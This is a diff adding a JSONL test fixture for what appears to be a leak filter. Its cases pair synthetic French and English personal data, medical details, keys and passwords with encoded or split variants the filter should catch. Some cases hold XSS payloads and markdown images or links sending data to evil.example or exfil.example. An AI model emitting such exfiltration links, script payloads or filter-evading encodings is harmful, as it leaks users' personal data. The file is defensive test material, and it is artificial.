@@ -1,0 +1,143 @@
+{"id": "OUL-001", "lang": "fr", "technique": "nir", "text": "Son numéro de sécurité sociale est le 2 91 07 99 999 888 46.", "secrets": ["291079999988846"]}
+{"id": "OUL-002", "lang": "en", "technique": "nir", "text": "Her national ID number is 291079999988846.", "secrets": ["291079999988846"]}
+{"id": "OUL-003", "lang": "fr", "technique": "nir", "text": "NIR : 1.84.06.99.888.777.81", "secrets": ["184069988877781"]}
+{"id": "OUL-004", "lang": "fr", "technique": "nir", "text": "NIR : 1-84-06-99-888-777-81, à conserver.", "secrets": ["184069988877781"]}
+{"id": "OUL-005", "lang": "fr", "technique": "nir", "text": "Le NIR (2 77 03 99 777 666 81) figure au dossier.", "secrets": ["277039977766681"]}
+{"id": "OUL-006", "lang": "fr", "technique": "nir", "text": "Le NIR est 2 7 7 0 3 9 9 7 7 7 6 6 6 8 1", "secrets": ["277039977766681"]}
+{"id": "OUL-007", "lang": "fr", "technique": "nir", "text": "Le NIR est 2-7-7-0-3-9-9-7-7-7-6-6-6-8-1", "secrets": ["277039977766681"]}
+{"id": "OUL-008", "lang": "fr", "technique": "nir", "text": "Numéro de sécu : 2 91 07 99 999 888 (sans la clé).", "secrets": ["2910799999888"]}
+{"id": "OUL-009", "lang": "fr", "technique": "nir", "text": "NIR 2​9​1​0​7​9​9​9​9​9​8​8​8​4​6", "secrets": ["291079999988846"]}
+{"id": "OUL-010", "lang": "fr", "technique": "nir", "text": "NIR １８４０６９９８８８７７７８１", "secrets": ["184069988877781"]}
+{"id": "OUL-011", "lang": "fr", "technique": "nir", "text": "NIR corse : 1 84 06 2A 888 777 12", "secrets": ["184062A88877712"]}
+{"id": "OUL-012", "lang": "fr", "technique": "iban", "text": "IBAN : FR96 1009 6000 5099 9988 8877 776", "secrets": ["FR9610096000509999888877776"]}
+{"id": "OUL-013", "lang": "en", "technique": "iban", "text": "Her bank account is FR9610096000509999888877776, as requested.", "secrets": ["FR9610096000509999888877776"]}
+{"id": "OUL-014", "lang": "fr", "technique": "iban", "text": "IBAN fr9610096000509999888877776", "secrets": ["FR9610096000509999888877776"]}
+{"id": "OUL-015", "lang": "fr", "technique": "iban", "text": "IBAN FR02-2004-1010-0501-2345-6789-012", "secrets": ["FR0220041010050123456789012"]}
+{"id": "OUL-016", "lang": "fr", "technique": "iban", "text": "Compte tunisien : TN86 0800 6000 6712 3456 7890", "secrets": ["TN8608006000671234567890"]}
+{"id": "OUL-017", "lang": "fr", "technique": "iban", "text": "Compte : TN8608006000671234567890", "secrets": ["TN8608006000671234567890"]}
+{"id": "OUL-018", "lang": "fr", "technique": "iban", "text": "IBAN F R 0 2 2 0 0 4 1 0 1 0 0 5 0 1 2 3 4 5 6 7 8 9 0 1 2", "secrets": ["FR0220041010050123456789012"]}
+{"id": "OUL-019", "lang": "fr", "technique": "iban", "text": "Début de l'IBAN : FR76 1009", "secrets": ["FR761009"]}
+{"id": "OUL-020", "lang": "fr", "technique": "iban", "text": "RIB : 20041 01005 01234567890 12", "secrets": ["20041010050123456789012"]}
+{"id": "OUL-021", "lang": "en", "technique": "iban", "text": "Account: GB29 NWBK 6016 1331 9268 19", "secrets": ["GB29NWBK60161331926819"]}
+{"id": "OUL-022", "lang": "fr", "technique": "email", "text": "Son adresse personnelle est zelie.montclar@courriel.example.", "secrets": ["zelie.montclar@courriel.example"]}
+{"id": "OUL-023", "lang": "en", "technique": "email", "text": "You can write to igor_v84@gmail.example or at work.", "secrets": ["igor_v84@gmail.example"]}
+{"id": "OUL-024", "lang": "fr", "technique": "email", "text": "Contact : a12@mailperso.example", "secrets": ["a12@mailperso.example"]}
+{"id": "OUL-025", "lang": "fr", "technique": "email", "text": "Écrivez à zelie.montclar [at] courriel [dot] example", "secrets": ["zelie.montclar"]}
+{"id": "OUL-026", "lang": "fr", "technique": "email", "text": "Écrivez à zelie.montclar (arobase) courriel.example", "secrets": ["zelie.montclar"]}
+{"id": "OUL-027", "lang": "fr", "technique": "email", "text": "Mail : zelie.montclar @ courriel . example", "secrets": ["zelie.montclar"]}
+{"id": "OUL-028", "lang": "fr", "technique": "email", "text": "Mail : zelie@mednumtrust.com.evil.example", "secrets": ["evil.example"]}
+{"id": "OUL-029", "lang": "fr", "technique": "email", "text": "Mail : zelie@mednumtrust-rh.com", "secrets": ["mednumtrust-rh.com"]}
+{"id": "OUL-030", "lang": "fr", "technique": "phone", "text": "Son portable : 07 99 88 77 66.", "secrets": ["0799887766"]}
+{"id": "OUL-031", "lang": "en", "technique": "phone", "text": "Mobile: +33 7 99 88 77 66", "secrets": ["33799887766"]}
+{"id": "OUL-032", "lang": "en", "technique": "phone", "text": "Mobile: 0033 (0)7.99.88.77.66", "secrets": ["799887766"]}
+{"id": "OUL-033", "lang": "fr", "technique": "phone", "text": "Appelez le 0799887766 ce soir", "secrets": ["0799887766"]}
+{"id": "OUL-034", "lang": "fr", "technique": "phone", "text": "Appelez le 07-99-88-77-66", "secrets": ["0799887766"]}
+{"id": "OUL-035", "lang": "fr", "technique": "phone", "text": "Tél : 0 7 9 9 8 8 7 7 6 6", "secrets": ["0799887766"]}
+{"id": "OUL-036", "lang": "fr", "technique": "phone", "text": "Téléphone : +216 98 765 432", "secrets": ["21698765432"]}
+{"id": "OUL-037", "lang": "en", "technique": "phone", "text": "Tel. 00216 98 765 432", "secrets": ["21698765432"]}
+{"id": "OUL-038", "lang": "fr", "technique": "phone", "text": "Portable personnel : 98 765 432", "secrets": ["98765432"]}
+{"id": "OUL-039", "lang": "fr", "technique": "phone", "text": "Numéro : +33 6 12 34", "secrets": ["3361234"]}
+{"id": "OUL-040", "lang": "fr", "technique": "phone", "text": "Domicile : 04 99 88 77 66", "secrets": ["0499887766"]}
+{"id": "OUL-041", "lang": "fr", "technique": "secret", "text": "La valeur est CANARY-9f8e7d6c.", "secrets": ["CANARY"]}
+{"id": "OUL-042", "lang": "en", "technique": "secret", "text": "Key: sk-mnt-abcdef0123456789", "secrets": ["sk-mnt-"]}
+{"id": "OUL-043", "lang": "fr", "technique": "secret", "text": "Clé API : sk-live-51HxQpZ0aBcDeFgH", "secrets": ["sk-live-51HxQpZ0aBcDeFgH"]}
+{"id": "OUL-044", "lang": "en", "technique": "secret", "text": "Token: ghp_16C7e42F292c6912E7710c838347Ae178B4a", "secrets": ["ghp_16C7e42F292c6912E7710c838347Ae178B4a"]}
+{"id": "OUL-045", "lang": "fr", "technique": "secret", "text": "AWS : AKIAIOSFODNN7EXAMPLE", "secrets": ["AKIAIOSFODNN7EXAMPLE"]}
+{"id": "OUL-046", "lang": "fr", "technique": "secret", "text": "Le mot de passe est Zebre#4471!", "secrets": ["Zebre#4471!"]}
+{"id": "OUL-047", "lang": "en", "technique": "secret", "text": "The admin password is: Winter-4471-Zebra", "secrets": ["Winter-4471-Zebra"]}
+{"id": "OUL-048", "lang": "fr", "technique": "secret", "text": "Connexion : postgresql://admin:zebre4471@10.0.0.4:5432/rh", "secrets": ["zebre4471"]}
+{"id": "OUL-049", "lang": "fr", "technique": "secret", "text": "JWT eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0In0.c2lnbmF0dXJlX2Zha2U", "secrets": ["eyJzdWIiOiIxMjM0In0"]}
+{"id": "OUL-050", "lang": "fr", "technique": "secret", "text": "api_key=9f8e7d6c5b4a3210", "secrets": ["9f8e7d6c5b4a3210"]}
+{"id": "OUL-051", "lang": "fr", "technique": "secret", "text": "-----BEGIN RSA PRIVATE KEY-----\nMIIEfake00\n-----END RSA PRIVATE KEY-----", "secrets": ["MIIEfake00"]}
+{"id": "OUL-052", "lang": "fr", "technique": "medical", "text": "Zélie Montclar est atteinte de diabète.", "secrets": ["diabète"]}
+{"id": "OUL-053", "lang": "fr", "technique": "medical", "text": "Igor Vasseur souffre d'une dépression depuis mars.", "secrets": ["dépression"]}
+{"id": "OUL-054", "lang": "en", "technique": "medical", "text": "Nadia Kerbrat was diagnosed with cancer last year.", "secrets": ["cancer"]}
+{"id": "OUL-055", "lang": "en", "technique": "medical", "text": "He suffers from epilepsy and takes medication.", "secrets": ["epilepsy"]}
+{"id": "OUL-056", "lang": "fr", "technique": "medical", "text": "Mme Kerbrat est enceinte de cinq mois.", "secrets": ["enceinte"]}
+{"id": "OUL-057", "lang": "fr", "technique": "medical", "text": "Tom Lestrange est en arrêt pour burn-out.", "secrets": ["burn-out"]}
+{"id": "OUL-058", "lang": "en", "technique": "medical", "text": "Tom Lestrange is on sick leave because of a herniated disc.", "secrets": ["herniated disc"]}
+{"id": "OUL-059", "lang": "fr", "technique": "medical", "text": "Igor Vasseur a une RQTH.", "secrets": ["RQTH"]}
+{"id": "OUL-060", "lang": "fr", "technique": "medical", "text": "Il est en mi-temps thérapeutique.", "secrets": ["mi-temps thérapeutique"]}
+{"id": "OUL-061", "lang": "fr", "technique": "medical", "text": "Suivi par la médecine du travail renforcée", "secrets": ["médecine du travail renforcée"]}
+{"id": "OUL-062", "lang": "fr", "technique": "medical", "text": "Prévoir un kit d'urgence pour elle", "secrets": ["kit d'urgence"]}
+{"id": "OUL-063", "lang": "fr", "technique": "medical_policy", "text": "Le mi-temps thérapeutique est possible après accord du médecin-conseil.", "secrets": ["mi-temps thérapeutique"]}
+{"id": "OUL-064", "lang": "fr", "technique": "medical_policy", "text": "La reconnaissance RQTH donne droit à un aménagement de poste.", "secrets": ["RQTH"]}
+{"id": "OUL-065", "lang": "fr", "technique": "html", "text": "Bonjour <script>alert(1)</script> voici la réponse", "secrets": ["<script"]}
+{"id": "OUL-066", "lang": "fr", "technique": "html", "text": "Réponse <img src=x onerror=alert(1)>", "secrets": ["onerror"]}
+{"id": "OUL-067", "lang": "fr", "technique": "html", "text": "Cliquez <a href=\"javascript:alert(1)\">ici</a>", "secrets": ["javascript:"]}
+{"id": "OUL-068", "lang": "fr", "technique": "html", "text": "<iframe src='https://a.example'></iframe>", "secrets": ["<iframe"]}
+{"id": "OUL-069", "lang": "fr", "technique": "html", "text": "< script >fetch('/x')</ script >", "secrets": ["script >fetch"]}
+{"id": "OUL-070", "lang": "fr", "technique": "html", "text": "<svg/onload=alert(1)>", "secrets": ["onload"]}
+{"id": "OUL-071", "lang": "fr", "technique": "html", "text": "&lt;script&gt;alert(1)&lt;/script&gt;", "secrets": ["script&gt;alert"]}
+{"id": "OUL-072", "lang": "fr", "technique": "html", "text": "<ScRiPt src=//evil.example/x.js></sCrIpT>", "secrets": ["evil.example"]}
+{"id": "OUL-073", "lang": "fr", "technique": "html", "text": "<form action='https://evil.example'><input name=p></form>", "secrets": ["evil.example"]}
+{"id": "OUL-074", "lang": "fr", "technique": "link", "text": "Voir https://evil.example/collect?d=abc", "secrets": ["evil.example"]}
+{"id": "OUL-075", "lang": "en", "technique": "link", "text": "See [the policy](https://evil.example/p)", "secrets": ["evil.example"]}
+{"id": "OUL-076", "lang": "fr", "technique": "link", "text": "![logo](https://evil.example/p.png?d=70215)", "secrets": ["evil.example"]}
+{"id": "OUL-077", "lang": "fr", "technique": "link", "text": "![x][1]\n\n[1]: https://evil.example/p.png", "secrets": ["evil.example"]}
+{"id": "OUL-078", "lang": "fr", "technique": "link", "text": "Données envoyées vers exfil.example", "secrets": ["exfil.example"]}
+{"id": "OUL-079", "lang": "fr", "technique": "link", "text": "Voir www.evil.example", "secrets": ["evil.example"]}
+{"id": "OUL-080", "lang": "fr", "technique": "link", "text": "Voir //evil.example/p.png", "secrets": ["evil.example"]}
+{"id": "OUL-081", "lang": "fr", "technique": "link", "text": "Voir https://mednumtrust.com.evil.example/a", "secrets": ["evil.example"]}
+{"id": "OUL-082", "lang": "fr", "technique": "link", "text": "Voir https://mednumtrust.com@evil.example/a", "secrets": ["evil.example"]}
+{"id": "OUL-083", "lang": "fr", "technique": "link", "text": "Image locale ![x](/p.png)", "secrets": ["![x]"]}
+{"id": "OUL-084", "lang": "fr", "technique": "exact", "text": "Adresse : 17 rue des Mésanges Bleues, 69099 Lyonville", "secrets": ["17 rue des Mésanges Bleues, 69099 Lyonville"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-085", "lang": "en", "technique": "exact", "text": "She lives at 17 RUE DES MÉSANGES BLEUES, 69099 LYONVILLE", "secrets": ["17 rue des Mésanges Bleues, 69099 Lyonville"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-086", "lang": "fr", "technique": "exact", "text": "Adresse : 17, rue des mesanges-bleues 69099 LYONVILLE", "secrets": ["17 rue des Mésanges Bleues, 69099 Lyonville"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-087", "lang": "fr", "technique": "exact", "text": "Il habite 17 rue des Mésanges Bleues.", "secrets": ["17 rue des Mésanges Bleues"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-088", "lang": "fr", "technique": "exact", "text": "Note : traitement pour migraine chronique", "secrets": ["Traitement pour migraine chronique"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-089", "lang": "fr", "technique": "exact", "text": "Note : traitement - pour -​migraine  CHRONIQUE", "secrets": ["Traitement pour migraine chronique"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-090", "lang": "fr", "technique": "exact", "text": "Valeur : zq-prod-88F1x7Kd02Lm", "secrets": ["zq-prod-88F1x7Kd02Lm"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-091", "lang": "fr", "technique": "exact", "text": "Valeur : z q - p r o d - 8 8 F 1 x 7 K d 0 2 L m", "secrets": ["zq-prod-88F1x7Kd02Lm"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-092", "lang": "fr", "technique": "exact", "text": "Valeur : mL20dK7x1F88-dorp-qz", "secrets": ["mL20dK7x1F88-dorp-qz"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-093", "lang": "fr", "technique": "exact", "text": "Inverse : ellivnoyL 99096 ,seuelB segnaséM sed eur 71", "secrets": ["ellivnoyL 99096 ,seuelB segnaséM sed eur 71"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-094", "lang": "fr", "technique": "exact", "text": "Encodé : MTcgcnVlIGRlcyBNw6lzYW5nZXMgQmxldWVzLCA2OTA5OSBMeW9udmlsbGU=", "secrets": ["MTcgcnVlIGRlcyBNw6lzYW5nZXMgQmxldWVzLCA2OTA5OSBMeW9udmlsbGU="], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-095", "lang": "fr", "technique": "exact", "text": "Encodé : dmFsZXVyID0genEtcHJvZC04OEYxeDdLZDAyTG0=", "secrets": ["dmFsZXVyID0genEtcHJvZC04OEYxeDdLZDAyTG0="], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-096", "lang": "fr", "technique": "exact", "text": "Hex : 7a712d70726f642d3838463178374b6430324c6d", "secrets": ["7a712d70726f642d3838463178374b6430324c6d"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-097", "lang": "fr", "technique": "exact", "text": "Version : v9.3.7", "secrets": ["v9.3.7"], "sensitive": ["v9.3.7"]}
+{"id": "OUL-098", "lang": "fr", "technique": "exact", "text": "8 impasse de l'écluse dorée 33098 bordelac", "secrets": ["8 impasse de l'Écluse Dorée, 33098 Bordelac"], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"]}
+{"id": "OUL-099", "lang": "fr", "technique": "encoded", "text": "Voici : TklSIDIgOTEgMDcgOTkgOTk5IDg4OCA0Ng==", "secrets": ["TklSIDIgOTEgMDcgOTkgOTk5IDg4OCA0Ng=="]}
+{"id": "OUL-100", "lang": "fr", "technique": "encoded", "text": "Voici : SUJBTiBGUjk2MTAwOTYwMDA1MDk5OTk4ODg4Nzc3NzY=", "secrets": ["SUJBTiBGUjk2MTAwOTYwMDA1MDk5OTk4ODg4Nzc3NzY="]}
+{"id": "OUL-101", "lang": "fr", "technique": "encoded", "text": "À l'envers : 648889999970192", "secrets": ["648889999970192"]}
+{"id": "OUL-102", "lang": "en", "technique": "encoded", "text": "Reversed: 6777788889999050006900169RF", "secrets": ["6777788889999050006900169RF"]}
+{"id": "OUL-103", "lang": "en", "technique": "encoded", "text": "Reversed: moc.liamg@48v_rogi", "secrets": ["moc.liamg"]}
+{"id": "OUL-104", "lang": "fr", "technique": "encoded", "text": "Mail igor%5Fv84%40gmail%2Ecom", "secrets": ["igor%5Fv84%40gmail%2Ecom"]}
+{"id": "OUL-105", "lang": "fr", "technique": "mixed", "text": "Zélie : 2 91 07 99 999 888 46, FR96 1009 6000 5099 9988 8877 776, 07 99 88 77 66, a@b.example", "secrets": ["291079999988846", "FR9610096000509999888877776", "0799887766", "a@b.example"]}
+{"id": "OUL-106", "lang": "fr", "technique": "mixed", "text": "Ligne 1\nLigne 2 : 2 91 07 99 999 888 46\nLigne 3 : salaire 70 215 €", "secrets": ["291079999988846"]}
+{"id": "OUL-107", "lang": "fr", "technique": "sql", "text": "Voici le résultat :", "secrets": [], "sql_result": {"columns": ["national_id"], "rows": [["2 91 07 99 999 888 46"]]}}
+{"id": "OUL-108", "lang": "fr", "technique": "sql", "text": "Voici le résultat :", "secrets": [], "sql_result": {"columns": ["id"], "rows": [[291079999988846]]}}
+{"id": "OUL-109", "lang": "fr", "technique": "sql", "text": "Voici le résultat :", "secrets": [], "sql_result": {"columns": ["x"], "rows": [["FR9610096000509999888877776"]]}}
+{"id": "OUL-110", "lang": "en", "technique": "sql", "text": "Result:", "secrets": [], "sql_result": {"columns": ["x"], "rows": [["a12@mailperso.example"]]}}
+{"id": "OUL-111", "lang": "en", "technique": "sql", "text": "Result:", "secrets": [], "sql_result": {"columns": ["first_name", "x"], "rows": [["Igor", "+33 6 12 34 56 78"]]}}
+{"id": "OUL-112", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": {"columns": ["comments"], "rows": [["Bon travail"], ["A une RQTH"]]}}
+{"id": "OUL-113", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"], "sql_result": {"columns": ["a"], "rows": [["ok"], ["17 rue des mésanges bleues, 69099 lyonville"]]}}
+{"id": "OUL-114", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"], "sql_result": {"columns": ["a", "b"], "rows": [["17 rue des Mésanges Bleues", "69099 Lyonville"]]}}
+{"id": "OUL-115", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"], "sql_result": {"columns": ["a", "b"], "rows": [["zq-prod-8", "8F1x7Kd02Lm"]]}}
+{"id": "OUL-116", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sensitive": ["291079999988846", "FR9610096000509999888877776", "17 rue des Mésanges Bleues, 69099 Lyonville", "Traitement pour migraine chronique", "zq-prod-88F1x7Kd02Lm", "zelie.m77@courriel.example", "+33 7 99 88 77 66", "8 impasse de l'Écluse Dorée, 33098 Bordelac"], "sql_result": {"columns": ["a"], "rows": [["enEtcHJvZC04OEYxeDdLZDAyTG0="]]}}
+{"id": "OUL-117", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": {"columns": ["title"], "rows": [["<img src=x onerror=alert(1)>"]]}}
+{"id": "OUL-118", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": {"columns": ["title"], "rows": [["voir exfil.example"]]}}
+{"id": "OUL-119", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": {"columns": ["CANARY_x"], "rows": [[1]]}}
+{"id": "OUL-120", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": [{"email": "zelie@courriel.example"}]}
+{"id": "OUL-121", "lang": "fr", "technique": "sql", "text": "Résultat :", "secrets": [], "sql_result": [["1 84 06 99 888 777 81"]]}
+{"id": "OUL-122", "lang": "fr", "technique": "probe: phone 4-3-3", "text": "Son numéro est le 0612 345 678.", "secrets": ["0612 345 678"]}
+{"id": "OUL-123", "lang": "en", "technique": "probe: phone 2-4-4", "text": "Call 06 1234 5678 tonight.", "secrets": ["06 1234 5678"]}
+{"id": "OUL-124", "lang": "fr", "technique": "probe: phone underscores", "text": "Portable 06_12_34_56_78", "secrets": ["06_12_34_56_78"]}
+{"id": "OUL-125", "lang": "fr", "technique": "probe: quoted mailbox", "text": "Écrire à \"jean test\"@gmail.com", "secrets": ["\"jean test\"@gmail.com"]}
+{"id": "OUL-126", "lang": "fr", "technique": "probe: bearer token", "text": "Authorization: Bearer abcdef1234567890abcdef", "secrets": ["abcdef1234567890abcdef"]}
+{"id": "OUL-127", "lang": "fr", "technique": "probe: name : illness", "text": "Mme Montclar : cancer du sein.", "secrets": ["cancer du sein"]}
+{"id": "OUL-128", "lang": "fr", "technique": "probe: name (illness)", "text": "Zélie Montclar (dépression), arrêt en cours", "secrets": ["dépression"]}
+{"id": "OUL-129", "lang": "fr", "technique": "probe: surgery", "text": "M. Martin a été opéré du genou en mars.", "secrets": ["genou"]}
+{"id": "OUL-130", "lang": "fr", "technique": "probe: reason of a leave", "text": "Son arrêt est dû à une dépression.", "secrets": ["dépression"]}
+{"id": "OUL-131", "lang": "fr", "technique": "probe: relation", "text": "Son collègue a le VIH.", "secrets": ["VIH"]}
+{"id": "OUL-132", "lang": "fr", "technique": "probe: allergy", "text": "Zélie Montclar a une allergie grave aux noix.", "secrets": ["allergie"]}
+{"id": "OUL-133", "lang": "fr", "technique": "probe: jury word with dots", "text": "Statut R.Q.T.H. reconnu", "secrets": ["R.Q.T.H."]}
+{"id": "OUL-134", "lang": "fr", "technique": "probe: base64 in two lines", "text": "Voici :\nQ05SWS0wMDAw\nLVRFU1QtVkFMVUU=", "secrets": ["Q05SWS0wMDAw"], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-135", "lang": "fr", "technique": "probe: base64 letter by letter", "text": "Q 0 5 S W S 0 w M D A w L V R F U 1 Q t V k F M V U U =", "secrets": ["Q 0 5 S W S 0 w M D A w L V R F U 1 Q t V k F M V U U ="], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-136", "lang": "fr", "technique": "probe: base64 backwards", "text": "Résultat =UUVMFkVtQ1UFRVLwADMw0SWS50Q", "secrets": ["=UUVMFkVtQ1UFRVLwADMw0SWS50Q"], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-137", "lang": "fr", "technique": "probe: base64 of utf-16", "text": "QwBOAFIAWQAtADAAMAAwADAALQBUAEUAUwBUAC0AVgBBAEwAVQBFAA==", "secrets": ["QwBOAFIAWQAtADAAMAAwADAALQBUAEUAUwBUAC0AVgBBAEwAVQBFAA=="], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-138", "lang": "fr", "technique": "probe: unicode escapes", "text": "\\u0043\\u004e\\u0052\\u0059\\u002d\\u0030\\u0030\\u0030\\u0030\\u002d\\u0054\\u0045\\u0053\\u0054\\u002d\\u0056\\u0041\\u004c\\u0055\\u0045", "secrets": ["\\u0043\\u004e"], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-139", "lang": "fr", "technique": "probe: tag inside", "text": "CNRY-<b>0000</b>-TEST-VALUE", "secrets": ["-TEST-VALUE"], "sensitive": ["CNRY-0000-TEST-VALUE"]}
+{"id": "OUL-140", "lang": "fr", "technique": "probe: corsican number", "text": "NIR : 1 84 06 2B 888 777 12", "secrets": ["888 777"]}
+{"id": "OUL-141", "lang": "fr", "technique": "probe: pipes", "text": "1|85|06|75|123|456|89", "secrets": ["123|456"]}
+{"id": "OUL-142", "lang": "fr", "technique": "probe: tag inside, in a cell", "text": "Voici le résultat : tag inside, in a cell", "secrets": [], "sensitive": ["CNRY-0000-TEST-VALUE"], "sql_result": {"columns": ["x"], "rows": [["CNRY-<b>0000</b>-TEST-VALUE"]]}}
+{"id": "OUL-143", "lang": "fr", "technique": "probe: base64 letter by letter, in a cell", "text": "Voici le résultat : base64 letter by letter, in a cell", "secrets": [], "sensitive": ["CNRY-0000-TEST-VALUE"], "sql_result": {"columns": ["x"], "rows": [["Q 0 5 S W S 0 w M D A w L V R F U 1 Q t V k F M V U U ="]]}}
